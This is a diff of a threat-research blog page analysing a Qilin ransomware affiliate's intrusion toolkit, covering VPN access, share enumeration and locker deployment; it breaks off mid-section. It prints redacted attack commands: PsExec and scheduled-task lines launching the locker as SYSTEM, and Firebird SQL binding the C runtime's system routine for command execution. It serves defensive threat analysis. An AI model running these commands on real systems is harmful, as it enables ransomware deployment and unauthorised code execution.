@@ -1,35 +1,24 @@
-<!DOCTYPE html>
+<!doctype html>
 <html lang="en">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Inside a Qilin Affiliate’s Intrusion Toolkit: From VPN Login to Locker | Chicken0248</title>
-    <meta name="description" content="Analysis of a Qilin ransomware affiliate’s staging server: VPN access, a share inventory, an SMB-to-WebDAV exfiltration relay, the locker configuration, and what failed." />
-    <meta property="og:type" content="article" />
-    <meta property="og:site_name" content="Chicken0248" />
-    <meta property="og:url" content="https://chicken0248.fyi/reports/qilin-affiliate-uncover/" />
-    <meta property="og:title" content="Inside a Qilin Affiliate’s Intrusion Toolkit: From VPN Login to Locker" />
-    <meta property="og:description" content="Analysis of a Qilin ransomware affiliate’s staging server: VPN access, a share inventory, an SMB-to-WebDAV exfiltration relay, the locker configuration, and what failed." />
-    <meta property="og:image" content="https://chicken0248.fyi/assets/reports/qilin-affiliate-uncover/cover.png" />
-    <meta name="twitter:card" content="summary_large_image" />
-    <meta name="twitter:site" content="@Chicken_0248" />
-    <meta name="twitter:title" content="Inside a Qilin Affiliate’s Intrusion Toolkit: From VPN Login to Locker" />
-    <meta name="twitter:description" content="Analysis of a Qilin ransomware affiliate’s staging server: VPN access, a share inventory, an SMB-to-WebDAV exfiltration relay, the locker configuration, and what failed." />
-    <meta name="twitter:image" content="https://chicken0248.fyi/assets/reports/qilin-affiliate-uncover/cover.png" />
-    <link rel="canonical" href="https://chicken0248.fyi/reports/qilin-affiliate-uncover/" />
-    <link rel="icon" href="/chicken0248.png" type="image/png">
-    <link rel="preconnect" href="https://fonts.googleapis.com">
-    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-    <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;600;700&display=swap" rel="stylesheet">
-    <script crossorigin src="https://unpkg.com/react@18/umd/react.production.min.js"></script>
-    <script crossorigin src="https://unpkg.com/react-dom@18/umd/react-dom.production.min.js"></script>
-    <script src="https://unpkg.com/@babel/standalone@7.29.2/babel.min.js"></script>
-    <script src="https://unpkg.com/lucide@1.14.0/dist/umd/lucide.min.js"></script>
-    <link rel="stylesheet" href="/themes/soc.css">
-    <script src="/themes/soc-theme.js"></script>
-    <script src="/themes/soc-nav.js"></script>
-    <script src="/themes/soc-components.js"></script>
-    <script type="application/ld+json">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Inside a Qilin Affiliate’s Intrusion Toolkit: From VPN Login to Locker · Chicken0248</title>
+<meta name="description" content="Qilin affiliate toolkit and intrusion workflow.">
+<meta property="og:type" content="article" />
+<meta property="og:site_name" content="Chicken0248" />
+<meta property="og:url" content="https://chicken0248.fyi/reports/qilin-affiliate-uncover/" />
+<meta property="og:title" content="Inside a Qilin Affiliate’s Intrusion Toolkit: From VPN Login to Locker" />
+<meta property="og:description" content="Analysis of a Qilin ransomware affiliate’s staging server: VPN access, a share inventory, an SMB-to-WebDAV exfiltration relay, the locker configuration, and what failed." />
+<meta property="og:image" content="https://chicken0248.fyi/assets/reports/qilin-affiliate-uncover/cover.png" />
+<meta name="twitter:card" content="summary_large_image" />
+<meta name="twitter:site" content="@Chicken_0248" />
+<meta name="twitter:title" content="Inside a Qilin Affiliate’s Intrusion Toolkit: From VPN Login to Locker" />
+<meta name="twitter:description" content="Analysis of a Qilin ransomware affiliate’s staging server: VPN access, a share inventory, an SMB-to-WebDAV exfiltration relay, the locker configuration, and what failed." />
+<meta name="twitter:image" content="https://chicken0248.fyi/assets/reports/qilin-affiliate-uncover/cover.png" />
+<link rel="canonical" href="https://chicken0248.fyi/reports/qilin-affiliate-uncover/" />
+<link rel="icon" href="/chicken0248.png" type="image/png">
+<script type="application/ld+json">
     {
       "@context": "https://schema.org",
       "@type": "BlogPosting",
@@ -44,173 +33,61 @@
       "url": "https://chicken0248.fyi/reports/qilin-affiliate-uncover/"
     }
     </script>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700&amp;family=JetBrains+Mono:wght@500;700&amp;display=swap" rel="stylesheet">
+<link rel="stylesheet" href="/assets/css/site.css">
+<script src="/assets/js/site.js" defer></script>
 </head>
 <body>
-    <a href="#main-content" class="sr-only focus:not-sr-only focus:absolute focus:top-4 focus:left-4 focus:z-[100] focus:bg-white focus:px-4 focus:py-2 focus:rounded-lg focus:shadow-lg focus:text-blue-600 focus:font-semibold">Skip to content</a>
-    <noscript>
-        <style>body{font-family:system-ui,sans-serif;display:flex;align-items:center;justify-content:center;min-height:100vh;margin:0}</style>
-        <div style="text-align:center;padding:2rem"><h1>JavaScript required</h1><p>This site requires JavaScript to display content.</p><a href="https://chicken0248.fyi">chicken0248.fyi</a></div>
-    </noscript>
-    <div id="root"></div>
+<a class="skip" href="#main">Skip to content</a>
+<div class="progress" aria-hidden="true"></div>
+<header class="dark hero-band">
+  <div class="glow glow-article" aria-hidden="true"></div>
+  <div class="wrap">
+    <header class="site-header">
+      <a class="brand" href="/">Chicken0248<span>.</span></a>
+      <div class="header-right">
+        <nav class="navlinks" aria-label="Main"><a href="/reports/index.html" aria-current="page">Reports</a><a href="/research/index.html">Research</a><a href="/reviews/index.html">Reviews</a><a href="/#labs">Labs</a><a href="/#certifications">Certifications</a></nav>
+        <a class="btn btn-ink" href="mailto:mr.warawut@chicken0248.fyi">Contact</a>
+        <details class="menu">
+          <summary class="icon-btn" aria-label="Menu"><svg viewBox="0 0 24 24" aria-hidden="true"><path d="M3 6h18v2H3zm0 5h18v2H3zm0 5h18v2H3z"/></svg></summary>
+          <nav class="menu-panel" aria-label="Main (mobile)"><a href="/reports/index.html" aria-current="page">Reports</a><a href="/research/index.html">Research</a><a href="/reviews/index.html">Reviews</a><a href="/#labs">Labs</a><a href="/#certifications">Certifications</a></nav>
+        </details>
+      </div>
+    </header>
+    <div class="art-hero">
+      <nav class="crumbs" aria-label="Breadcrumb"><a href="/">Home</a> / <a href="/reports/index.html">Reports</a> / <span aria-current="page">Qilin Affiliate</span></nav>
+      <div class="kind"><span class="pill pill-ink">THREAT RESEARCH</span><span class="pill pill-dark">Ransomware</span><span class="pill pill-tlp">TLP:CLEAR</span></div>
+      <h1>Inside a Qilin Affiliate’s Intrusion Toolkit: From VPN Login to Locker</h1>
+      <p class="dek">Qilin affiliate toolkit and intrusion workflow</p>
+      <div class="art-meta"><span><b>December 4, 2026</b></span><span>28 min read</span><span>Warawut Manosong (Chicken0248)</span></div>
+      <dl class="facts facts-dark">
+        <div><dt>Platform</dt><dd>Qilin affiliate toolkit</dd></div><div><dt>Date of report</dt><dd>December 4, 2026</dd></div><div><dt>Prepared by</dt><dd>Warawut Manosong (Chicken0248)</dd></div><div><dt>Classification</dt><dd>TLP:CLEAR</dd></div>
+      </dl>
+    </div>
+  </div>
+</header>
+<main id="main">
+<div class="cover-band"><div class="wrap"><figure class="cover"><img src="/assets/reports/qilin-affiliate-uncover/cover.png" alt="Inside a Qilin Affiliate’s Intrusion Toolkit: From VPN Login to Locker" width="1200" height="630"></figure></div></div>
+<div class="wrap">
+  <div class="art-body">
+    <article class="prose">
+<details class="toc-mobile"><summary>On this page</summary><ol><li><a href="#summary">Case Summary</a></li><li><a href="#initial-access">Initial Access</a></li><li><a href="#execution">Execution</a></li><li><a href="#persistence">Persistence</a></li><li><a href="#defense-impairment">Defense Impairment</a></li><li><a href="#credential-access">Credential Access</a></li><li><a href="#discovery">Discovery</a></li><li><a href="#lateral-movement">Lateral Movement</a></li><li><a href="#collection">Collection</a></li><li><a href="#command-and-control">Command and Control</a></li><li><a href="#exfiltration">Exfiltration</a></li><li><a href="#impact">Impact</a></li><li><a href="#timeline">Timeline</a></li><li><a href="#indicators">Indicators</a></li><li><a href="#detections">Detections</a></li><li><a href="#appendix-attack">MITRE ATT&amp;CK</a></li><li><a href="#scope">Scope</a></li></ol></details>
 
-    <script type="text/babel">
-        const { useState, useEffect, useRef } = React;
+<aside class="takeaways" aria-labelledby="kt"><p class="lbl" id="kt">Key takeaways</p><ul><li>A Qilin affiliate logged in to the victim’s SSL-VPN with an ordinary user account, and had a locker running on the domain controller within 18 hours.</li><li>The threat actor listed 4.6 million share entries in 94 minutes and built a rclone relay to push documents out through an HTTP proxy. I found no sign that the relay ran.</li><li>On the backup server, ransom notes went into 46 folders and 292 files in one share were renamed in 11 seconds. On a third server, eleven launch variants all failed.</li><li>Defender, the firewall and two Webroot service keys were switched off before launches. Every step used built-in Windows features or public tools.</li><li>The threat actor’s monitoring went blank on the third day and never recovered, and every PetitPotam attempt failed.</li></ul></aside>
+<section id="summary" aria-labelledby="summary-h">
+<h2 id="summary-h"><span class="num">01</span>Case Summary</h2>
+<p>This intrusion started with a login to the victim’s FortiGate SSL-VPN using an ordinary user account with a weak password. The files do not show where the password came from. I suspect the threat actor bought it, from stealer logs or a breach dump sold on dark web markets, or it could have come from an insider. There are a lot of possibilities here. The first session lasted under a minute with no sign of any data moving, and I suspect it was a connection test.</p><p>The threat actor worked from a staging server of their own, which held their scripts, tools and logs. About two hours after the VPN test they used it to list every share on the victim’s domain controller, which was also the main file server. They were able to list 4.6 million entries in 94 minutes. After confirming that the files could be exfiltrated, and before deploying the locker, the threat actor started working on the exfiltration tool, about 9 hours after the test. They built a relay for six rclone workers that can run at once to copy the files out of the network to an outside WebDAV destination, through an HTTP proxy.</p><p>The threat actor also had three versions of the Qilin locker: a plain build, a UPX-packed one and one with a code-signing blob appended. The build dates to about an hour and a half before the VPN test. By 18 hours after the test the threat actor held a Kerberos ticket for the domain administrator and was running the locker on the domain controller. I have no idea how they obtained the ticket or the administrator credentials, since no script or command history was exposed that I could work from.</p><p>To follow the encryption, the threat actor left scripts on the staging server that checked the victim servers every few minutes. The first check came about 10 minutes after the Kerberos ticket file was saved, and it found the locker already running on the domain controller. I cannot say when it started, only that it was before that check. So the whole thing, from the VPN test to a running locker, took 18 hours at most. On the backup server the locker kept renaming files until it stopped about 2 hours 13 minutes after the first check, with 445 files renamed in the folder being watched. The threat actor did not stop at the backup server. They also went after a third server, which ran the database software, and every attempt to launch the locker there failed. Over 26 minutes they tried eleven ways, from a PsExec launch and running the locker straight from disk, to a scheduled task, to stopping the endpoint security services first, and finally to copying ping.exe under a new name to see what was being blocked. Together they show what the threat actor knows and how they work around a block.</p><p>Almost a day after the test, the threat actor tried to make a workstation authenticate to the staging server, which could be an attempt to relay that login and reach more systems. Every attempt failed. Around the same time, a 580 MB Windows backup image of a victim server appeared on the staging server. On the third day the threat actor’s scripts stopped getting any answer from the victim servers, all at the same time, and never got one again. That could mean the threat actor lost access to the network or the victim noticed and blocked them. Thirteen minutes earlier, a copy of the ransom note named after the third server had been saved on the staging server. The scripts kept running and kept logging the same empty results, and they were still running five days after the test. Figure 1 shows the intrusion at a glance, and the timeline is further down.</p><figure><img src="/assets/reports/qilin-affiliate-uncover/workshop-diagram.svg" alt="Diagram of the intrusion: the threat actor&#x27;s tools on the staging server, the victim systems each one reached, and the outside proxy the relay uploads to. Solid arrows are proven, dotted arrows are staged or failed" loading="lazy"><figcaption>Figure 1: The threat actor’s tools on the staging server, the victim systems each one reached and what the files show about the outcome. <a href="/assets/reports/qilin-affiliate-uncover/workshop-diagram.svg" target="_blank" rel="noopener noreferrer">Open full size</a>.</figcaption></figure><p>The ransom note and the locker settings are both Qilin’s, so I am confident the threat actor is a Qilin affiliate.</p>
+</section>
 
-        const { SocClock, Icon, ThemeToggle, CodeBlock: CB, Img: ImgBase, KeyTakeaways } = window.SocComponents;
-
-        // Auto-derived from URL, no placeholder needed
-        const IMG = '/assets/reports/' + window.location.pathname.split('/').filter(p => p && p !== 'index.html').pop();
-
-        // ── Inline components (copy verbatim, do not modify) ──
-
-        const ReportSection = ({ id, title, icon, children }) => (
-            <section id={id} className="ir-section" style={{marginBottom:'32px'}}>
-                <div className="ir-section-title">
-                    <div className="ir-section-icon"><Icon name={icon} className="w-4 h-4" style={{color:'var(--soc-rd)'}} /></div>
-                    {title}
-                </div>
-                <div style={{display:'flex',flexDirection:'column',gap:'14px'}}>{children}</div>
-            </section>
-        );
-
-        const SubSection = ({ title, children }) => (
-            <div style={{display:'flex',flexDirection:'column',gap:'10px'}}>
-                <h3 className="ir-subsection">{title}</h3>
-                {children}
-            </div>
-        );
-
-        const ReportTable = ({ headers, rows, compact }) => (
-            <div className="ir-table-wrap">
-                <table className="ir-table" style={compact ? {fontSize:'11px'} : {}}>
-                    <thead><tr>{headers.map((h, i) => <th key={i}>{h}</th>)}</tr></thead>
-                    <tbody>{rows.map((row, i) => (
-                        <tr key={i}>{row.map((cell, j) => <td key={j} dangerouslySetInnerHTML={{ __html: cell }}></td>)}</tr>
-                    ))}</tbody>
-                </table>
-            </div>
-        );
-
-        const CodeBlock = (props) => <CB prefix="ir" {...props} />;
-        const Img = (props) => <ImgBase base={IMG} prefix="ir" {...props} />;
-
-        const B = ({ children }) => <strong>{children}</strong>;
-        const C = ({ children }) => <code className="ir-c">{children}</code>;
-
-        // ── App ──
-
-        const App = () => {
-            const tocItems = [
-                { id: 'summary',            label: 'Case Summary',        icon: 'FileText'     },
-                { id: 'initial-access',     label: 'Initial Access',      icon: 'Globe'        },
-                { id: 'execution',          label: 'Execution',           icon: 'Terminal'     },
-                { id: 'persistence',        label: 'Persistence',         icon: 'Repeat'       },
-                { id: 'defense-impairment', label: 'Defense Impairment',  icon: 'ShieldOff'    },
-                { id: 'credential-access',  label: 'Credential Access',   icon: 'Key'          },
-                { id: 'discovery',          label: 'Discovery',           icon: 'Search'       },
-                { id: 'lateral-movement',   label: 'Lateral Movement',    icon: 'Network'      },
-                { id: 'collection',         label: 'Collection',          icon: 'Archive'      },
-                { id: 'command-and-control',label: 'Command and Control', icon: 'Radio'        },
-                { id: 'exfiltration',       label: 'Exfiltration',        icon: 'Upload'       },
-                { id: 'impact',             label: 'Impact',              icon: 'Lock'         },
-                { id: 'timeline',           label: 'Timeline',            icon: 'Clock'        },
-                { id: 'indicators',         label: 'Indicators',          icon: 'AlertTriangle'},
-                { id: 'detections',         label: 'Detections',          icon: 'Shield'       },
-                { id: 'appendix-attack',    label: 'MITRE ATT&CK',        icon: 'Crosshair'    },
-                { id: 'scope',              label: 'Scope',               icon: 'AlertOctagon' },
-            ];
-
-            return (
-                <div style={{minHeight:'100vh',background:'var(--soc-bg)'}}>
-
-                    <div className="soc-tb">
-                        <div className="soc-tb-row">
-                            <a href="/" className="soc-live" style={{textDecoration:"none",color:"inherit"}}>UPLINK</a>
-                            <span className="soc-crumb hidden md:flex">
-                                SOC <span style={{color:'var(--soc-ink4)',margin:'0 4px'}}>/</span>
-                                <a href="/" style={{color:'var(--soc-ink3)',textDecoration:'none'}}>OPERATOR.PROFILE</a>
-                                <span style={{color:'var(--soc-ink4)',margin:'0 4px'}}>/</span>
-                                <a href="/reports/" style={{color:'var(--soc-ink3)',textDecoration:'none'}}>REPORTS</a>
-                                <span style={{color:'var(--soc-ink4)',margin:'0 4px'}}>/</span>
-                                <b>QILIN-AFFILIATE-UNCOVER</b>
-                            </span>
-                            <span className="hidden md:flex" style={{marginLeft:'auto',gap:'8px',alignItems:'center'}}>
-                                <span className="sev cyan"><span className="dot"></span>TLP:CLEAR</span>
-                                <span className="sev amber"><span className="dot"></span>RANSOMWARE</span>
-                            </span>
-                            <span className="hidden md:block"><SocClock /></span>
-                            <span style={{flex:1}} className="md:hidden" />
-                            <ThemeToggle />
-                        </div>
-                    </div>
-
-                    <main id="main-content" className="soc-article soc-article-ir animate-fadeIn">
-
-                        <div className="ir-cover">
-                            <img src="/assets/reports/qilin-affiliate-uncover/cover.png" alt="Inside a Qilin Affiliate’s Intrusion Toolkit: From VPN Login to Locker" />
-                            <div className="ir-cover-overlay" />
-                            <div className="ir-cover-content">
-                                <h1 className="ir-cover-title">Inside a Qilin Affiliate’s Intrusion Toolkit: From VPN Login to Locker</h1>
-                                <div style={{display:'flex',flexWrap:'wrap',gap:'8px'}}>
-                                    <span className="sev cyan"><span className="dot"></span>Ransomware</span>
-                                    <span className="sev amber"><span className="dot"></span>Nov 2026</span>
-                                    <span className="sev cyan"><span className="dot"></span>TLP:CLEAR</span>
-                                </div>
-                            </div>
-                        </div>
-
-                        <div className="ir-meta-grid" style={{marginBottom:'20px'}}>
-                            <div><div className="ir-meta-lbl">Platform</div><div className="ir-meta-val">Qilin affiliate toolkit</div></div>
-                            <div><div className="ir-meta-lbl">Date of Report</div><div className="ir-meta-val">December 4, 2026</div></div>
-                            <div><div className="ir-meta-lbl">Prepared By</div><div className="ir-meta-val">Warawut Manosong (Chicken0248)</div></div>
-                            <div><div className="ir-meta-lbl">Classification</div><div className="ir-meta-val" style={{color:'var(--soc-cy)'}}>TLP:CLEAR</div></div>
-                        </div>
-
-                        <KeyTakeaways items={[
-                            "A Qilin affiliate logged in to the victim’s SSL-VPN with an ordinary user account, and had a locker running on the domain controller within 18 hours.",
-                            "The threat actor listed 4.6 million share entries in 94 minutes and built a rclone relay to push documents out through an HTTP proxy. I found no sign that the relay ran.",
-                            "On the backup server, ransom notes went into 46 folders and 292 files in one share were renamed in 11 seconds. On a third server, eleven launch variants all failed.",
-                            "Defender, the firewall and two Webroot service keys were switched off before launches. Every step used built-in Windows features or public tools.",
-                            "The threat actor’s monitoring went blank on the third day and never recovered, and every PetitPotam attempt failed.",
-                        ]} />
-
-                        <div className="ir-toc" style={{marginTop:'20px',marginBottom:'28px'}}>
-                            <div className="ir-toc-title">Table of Contents</div>
-                            <div style={{display:'grid',gridTemplateColumns:'repeat(auto-fill,minmax(200px,1fr))',gap:'2px'}}>
-                                {tocItems.map((item, i) => (
-                                    <a key={item.id} href={`#${item.id}`} className="ir-toc-item">
-                                        <Icon name={item.icon} className="w-3.5 h-3.5" style={{color:'var(--soc-ink4)'}} />
-                                        <span className="ir-toc-num">{i + 1}.</span>
-                                        <span>{item.label}</span>
-                                    </a>
-                                ))}
-                            </div>
-                        </div>
-
-                        <ReportSection id="summary" title="Case Summary" icon="FileText">
-                            <p className="ir-p">This intrusion started with a login to the victim’s FortiGate SSL-VPN using an ordinary user account with a weak password. The files do not show where the password came from. I suspect the threat actor bought it, from stealer logs or a breach dump sold on dark web markets, or it could have come from an insider. There are a lot of possibilities here. The first session lasted under a minute with no sign of any data moving, and I suspect it was a connection test.</p>
-                            <p className="ir-p">The threat actor worked from a staging server of their own, which held their scripts, tools and logs. About two hours after the VPN test they used it to list every share on the victim’s domain controller, which was also the main file server. They were able to list 4.6 million entries in 94 minutes. After confirming that the files could be exfiltrated, and before deploying the locker, the threat actor started working on the exfiltration tool, about 9 hours after the test. They built a relay for six rclone workers that can run at once to copy the files out of the network to an outside WebDAV destination, through an HTTP proxy.</p>
-                            <p className="ir-p">The threat actor also had three versions of the Qilin locker: a plain build, a UPX-packed one and one with a code-signing blob appended. The build dates to about an hour and a half before the VPN test. By 18 hours after the test the threat actor held a Kerberos ticket for the domain administrator and was running the locker on the domain controller. I have no idea how they obtained the ticket or the administrator credentials, since no script or command history was exposed that I could work from.</p>
-                            <p className="ir-p">To follow the encryption, the threat actor left scripts on the staging server that checked the victim servers every few minutes. The first check came about 10 minutes after the Kerberos ticket file was saved, and it found the locker already running on the domain controller. I cannot say when it started, only that it was before that check. So the whole thing, from the VPN test to a running locker, took 18 hours at most. On the backup server the locker kept renaming files until it stopped about 2 hours 13 minutes after the first check, with 445 files renamed in the folder being watched. The threat actor did not stop at the backup server. They also went after a third server, which ran the database software, and every attempt to launch the locker there failed. Over 26 minutes they tried eleven ways, from a PsExec launch and running the locker straight from disk, to a scheduled task, to stopping the endpoint security services first, and finally to copying ping.exe under a new name to see what was being blocked. Together they show what the threat actor knows and how they work around a block.</p>
-                            <p className="ir-p">Almost a day after the test, the threat actor tried to make a workstation authenticate to the staging server, which could be an attempt to relay that login and reach more systems. Every attempt failed. Around the same time, a 580 MB Windows backup image of a victim server appeared on the staging server. On the third day the threat actor’s scripts stopped getting any answer from the victim servers, all at the same time, and never got one again. That could mean the threat actor lost access to the network or the victim noticed and blocked them. Thirteen minutes earlier, a copy of the ransom note named after the third server had been saved on the staging server. The scripts kept running and kept logging the same empty results, and they were still running five days after the test. Figure 1 shows the intrusion at a glance, and the timeline is further down.</p>
-                            <figure className="ir-figure">
-                                <div style={{overflowX:'auto'}}>
-                                    <img src={IMG + '/workshop-diagram.svg'} alt="Diagram of the intrusion: the threat actor's tools on the staging server, the victim systems each one reached, and the outside proxy the relay uploads to. Solid arrows are proven, dotted arrows are staged or failed" style={{minWidth:'1100px',width:'100%'}} loading="lazy" />
-                                </div>
-                                <figcaption>Figure 1: The threat actor’s tools on the staging server, the victim systems each one reached and what the files show about the outcome. <a href={IMG + '/workshop-diagram.svg'} target="_blank" rel="noopener noreferrer" style={{color:'var(--soc-cy)'}}>Open full size</a>.</figcaption>
-                            </figure>
-                            <p className="ir-p">The ransom note and the locker settings are both Qilin’s, so I am confident the threat actor is a Qilin affiliate.</p>
-                        </ReportSection>
-
-                        <ReportSection id="initial-access" title="Initial Access" icon="Globe">
-                            <p className="ir-p">The threat actor connected to the victim’s FortiGate SSL-VPN with an ordinary user account. The password followed a common default pattern.</p>
-                            <p className="ir-p">The VPN client on the staging server logged a tunnel that came up, received an internal address and the victim’s DNS settings, and closed in under a minute with no bytes sent or received.</p>
-                            <figure className="ir-figure">
-                                <CodeBlock language="VPN client log, first session (redacted)" prefix="ir">{String.raw`INFO:   Connected to gateway.
+<section id="initial-access" aria-labelledby="initial-access-h">
+<h2 id="initial-access-h"><span class="num">02</span>Initial Access</h2>
+<p>The threat actor connected to the victim’s FortiGate SSL-VPN with an ordinary user account. The password followed a common default pattern.</p><p>The VPN client on the staging server logged a tunnel that came up, received an internal address and the victim’s DNS settings, and closed in under a minute with no bytes sent or received.</p><figure><pre class="has-copy"><span class="code-label">VPN client log, first session (redacted)</span><code>INFO:   Connected to gateway.
 INFO:   Authenticated.
 INFO:   Remote gateway has allocated a VPN.
 Using interface ppp0
-INFO:   Got addresses: [<internal address>], ns [<victim DNS>, 8.8.8.8], ns_suffix [<victim domain>]
+INFO:   Got addresses: [&lt;internal address&gt;], ns [&lt;victim DNS&gt;, 8.8.8.8], ns_suffix [&lt;victim domain&gt;]
 INFO:   Negotiation complete.
 INFO:   Tunnel is up and running.
 INFO:   Cancelling threads...
@@ -219,113 +96,76 @@ Modem hangup
 Connect time 0.4 minutes.
 Sent 0 bytes, received 0 bytes.
 Connection terminated.
-INFO:   Logged out.`}</CodeBlock>
-                                <figcaption>The VPN client log from the first session. Addresses and the domain name are replaced with labels.</figcaption>
-                            </figure>
-                            <p className="ir-p">This could be a connectivity test. The files hold no scan, password spray or phishing material, which fits a credential bought ready-made. That is a suspicion, since nothing in the files confirms it.</p>
-                            <p className="ir-p">The locker was built 85 minutes before the VPN client configuration was last written, going by the executable’s header time. Qilin builds carry a per-victim ID, so the locker could have been generated for this victim before access was confirmed.</p>
-                        </ReportSection>
+INFO:   Logged out.</code></pre><figcaption>The VPN client log from the first session. Addresses and the domain name are replaced with labels.</figcaption></figure><p>This could be a connectivity test. The files hold no scan, password spray or phishing material, which fits a credential bought ready-made. That is a suspicion, since nothing in the files confirms it.</p><p>The locker was built 85 minutes before the VPN client configuration was last written, going by the executable’s header time. Qilin builds carry a per-victim ID, so the locker could have been generated for this victim before access was confirmed.</p>
+</section>
 
-                        <ReportSection id="execution" title="Execution" icon="Terminal">
-                            <p className="ir-p">The threat actor kept the locker, the launch scripts and their output in a folder named win9. It exists in three places, under System32, ProgramData and Temp, and every launch below runs from one of them. The threat actor mainly used PsExec to deploy the locker on the victim’s servers, which matches public reporting on how Qilin operators work. The -c and -s options copy the executable to the target and run it as SYSTEM.</p>
-                            <CodeBlock language="PsExec launch (server name, domain, administrator password and locker password replaced)">{String.raw`PSEXEC64.EXE -accepteula \\<server> -u <domain>\administrator -p <password> -s -c -f agent1.exe --password <value> --no-zero --no-domain --no-network`}</CodeBlock>
-                            <p className="ir-p">The locker is told to stay local with --no-domain and --no-network, so each server needed its own launch. A second route in the scripts is a scheduled task that runs once as SYSTEM.</p>
-                            <CodeBlock language="Scheduled-task launch (task name and locker password replaced)">{String.raw`schtasks /create /F /TN <task> /TR "agent1.exe --password <value> --no-zero --no-domain --no-network --no-destruct --force --debug" /SC ONCE /ST 23:59 /RU SYSTEM /RL HIGHEST
-schtasks /run /TN <task>`}</CodeBlock>
-                            <p className="ir-p">The saved results all come from the third server, the one running the Firebird database service, and there the launch kept failing. No saved result ties either method to the domain controller, where the locker was already running at the first check, but it is possible that the threat actor used PsExec there too. The threat actor tried eleven variants in 26 minutes, starting about 18 hours 12 minutes after the test. They went from direct PsExec to the scheduled task, then stopped two services first, then renamed the locker, and in the end copied ping.exe to a new name and ran it from the same folder. That last variant could be a test of whether the block applied to the program or to the folder.</p>
-                            <p className="ir-p">Running the locker from its folder failed with Access is denied (error 5), even though the file was there at full size. The renamed copy failed with file not found (error 9009) seconds after it was copied, so something deleted it. This could be security software blocking the locker and then deleting it. A process list from that server about a day after the test shows the Firebird service and Microsoft Defender’s engine, and no Webroot agent. The threat actor tried again the next day and it still failed with file not found.</p>
-                            <figure className="ir-figure">
-                                <CodeBlock language="Launch results on the third server" prefix="ir">{String.raw`Variant run directly from disk
+<section id="execution" aria-labelledby="execution-h">
+<h2 id="execution-h"><span class="num">03</span>Execution</h2>
+<p>The threat actor kept the locker, the launch scripts and their output in a folder named win9. It exists in three places, under System32, ProgramData and Temp, and every launch below runs from one of them. The threat actor mainly used PsExec to deploy the locker on the victim’s servers, which matches public reporting on how Qilin operators work. The -c and -s options copy the executable to the target and run it as SYSTEM.</p><pre class="has-copy"><span class="code-label">PsExec launch (server name, domain, administrator password and locker password replaced)</span><code>PSEXEC64.EXE -accepteula \\&lt;server&gt; -u &lt;domain&gt;\administrator -p &lt;password&gt; -s -c -f agent1.exe --password &lt;value&gt; --no-zero --no-domain --no-network</code></pre><p>The locker is told to stay local with --no-domain and --no-network, so each server needed its own launch. A second route in the scripts is a scheduled task that runs once as SYSTEM.</p><pre class="has-copy"><span class="code-label">Scheduled-task launch (task name and locker password replaced)</span><code>schtasks /create /F /TN &lt;task&gt; /TR &quot;agent1.exe --password &lt;value&gt; --no-zero --no-domain --no-network --no-destruct --force --debug&quot; /SC ONCE /ST 23:59 /RU SYSTEM /RL HIGHEST
+schtasks /run /TN &lt;task&gt;</code></pre><p>The saved results all come from the third server, the one running the Firebird database service, and there the launch kept failing. No saved result ties either method to the domain controller, where the locker was already running at the first check, but it is possible that the threat actor used PsExec there too. The threat actor tried eleven variants in 26 minutes, starting about 18 hours 12 minutes after the test. They went from direct PsExec to the scheduled task, then stopped two services first, then renamed the locker, and in the end copied ping.exe to a new name and ran it from the same folder. That last variant could be a test of whether the block applied to the program or to the folder.</p><p>Running the locker from its folder failed with Access is denied (error 5), even though the file was there at full size. The renamed copy failed with file not found (error 9009) seconds after it was copied, so something deleted it. This could be security software blocking the locker and then deleting it. A process list from that server about a day after the test shows the Firebird service and Microsoft Defender’s engine, and no Webroot agent. The threat actor tried again the next day and it still failed with file not found.</p><figure><pre class="has-copy"><span class="code-label">Launch results on the third server</span><code>Variant run directly from disk
  Directory of C:\ProgramData\win9
-<date>         4,920,832 agent1.exe
+&lt;date&gt;         4,920,832 agent1.exe
 Access is denied.
 RC=5
 
 Variant copying the locker to a new name, then running it
-'C:\Windows\System32\win9\a.exe' is not recognized as an internal or
+&#x27;C:\Windows\System32\win9\a.exe&#x27; is not recognized as an internal or
 external command, operable program or batch file.
 RC=9009
 
 Last variant: a copy of a Windows system binary under a new name
 1 file(s) copied.
-RC=0`}</CodeBlock>
-                                <figcaption>Results of three of the eleven launch variants. The volume serial, free space and file date are not shown.</figcaption>
-                            </figure>
-                            <p className="ir-p">In parallel the threat actor tried to run commands through the Firebird service. The SQL scripts connect with the product’s default administrator account, create a database in a temp folder, declare an external function bound to the C runtime’s system routine, and call it to write a marker file.</p>
-                            <CodeBlock language="Database command-execution attempt (abridged; server, database name and password replaced)">{String.raw`CREATE DATABASE '<server>:C:\Windows\Temp\<name>.fdb' USER 'SYSDBA' PASSWORD '<default>';
-DECLARE EXTERNAL FUNCTION syscall CSTRING(1024) RETURNS INTEGER BY VALUE ENTRY_POINT 'system' MODULE_NAME 'msvcrt';
-SELECT syscall('cmd /c mkdir C:\Windows\Temp\win9 2>nul & echo ORACLE_OK>C:\Windows\Temp\win9\oracle.txt') FROM RDB$DATABASE;`}</CodeBlock>
-                            <p className="ir-p">There are six SQL variants and three small C test programs built against public Firebird 2.5 sources. No marker file or output was saved, so I treat the attack as staged.</p>
-                        </ReportSection>
+RC=0</code></pre><figcaption>Results of three of the eleven launch variants. The volume serial, free space and file date are not shown.</figcaption></figure><p>In parallel the threat actor tried to run commands through the Firebird service. The SQL scripts connect with the product’s default administrator account, create a database in a temp folder, declare an external function bound to the C runtime’s system routine, and call it to write a marker file.</p><pre class="has-copy"><span class="code-label">Database command-execution attempt (abridged; server, database name and password replaced)</span><code>CREATE DATABASE &#x27;&lt;server&gt;:C:\Windows\Temp\&lt;name&gt;.fdb&#x27; USER &#x27;SYSDBA&#x27; PASSWORD &#x27;&lt;default&gt;&#x27;;
+DECLARE EXTERNAL FUNCTION syscall CSTRING(1024) RETURNS INTEGER BY VALUE ENTRY_POINT &#x27;system&#x27; MODULE_NAME &#x27;msvcrt&#x27;;
